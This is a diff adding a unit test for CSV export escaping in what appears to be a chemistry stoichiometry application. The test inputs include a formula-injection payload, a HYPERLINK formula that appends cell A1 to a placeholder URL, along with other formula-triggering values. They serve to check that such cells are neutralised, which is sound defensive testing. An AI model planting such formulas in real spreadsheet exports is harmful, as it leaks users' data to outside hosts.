@@ -96,6 +96,13 @@ static void test_stoichiometryMath() {
               "var txt = toCanvasText(c1, 'Balanced (C11H12O6 · Charge 0)');"
               "csv.indexOf('C9H8O4') !== -1 && csv.indexOf('84.9') !== -1 && txt.indexOf('Aspirin') !== -1 && txt.indexOf('84.9%') !== -1") == QLatin1String("true"),
           "toCsv and toCanvasText include formulas and yield");
+    CHECK(run(js,
+              "var evil = [_csvField('=HYPERLINK(\"http://x/?\"&A1,\"click\")'), _csvField('+1+2'), _csvField('-cmd'),"
+              " _csvField('@SUM(A1)'), _csvField('\\tx'), _csvField('\\rx'), _csvField('-1.50'), _csvField('Aspirin')];"
+              "evil[0] === '\"\\'=HYPERLINK(\"\"http://x/?\"\"&A1,\"\"click\"\")\"' && evil[1] === \"'+1+2\" && evil[2] === \"'-cmd\""
+              " && evil[3] === \"'@SUM(A1)\" && evil[4] === \"'\\tx\" && evil[5] === '\"\\'\\rx\"' && evil[6] === '-1.50' && evil[7] === 'Aspirin'")
+              == QLatin1String("true"),
+          "CSV fields starting with = + - @ tab or CR are prefixed with ' (numbers untouched)");
 
     // Regression: same-formula products keep identity across reorder, delete, min-AtomId edit, and validation
     run(js,
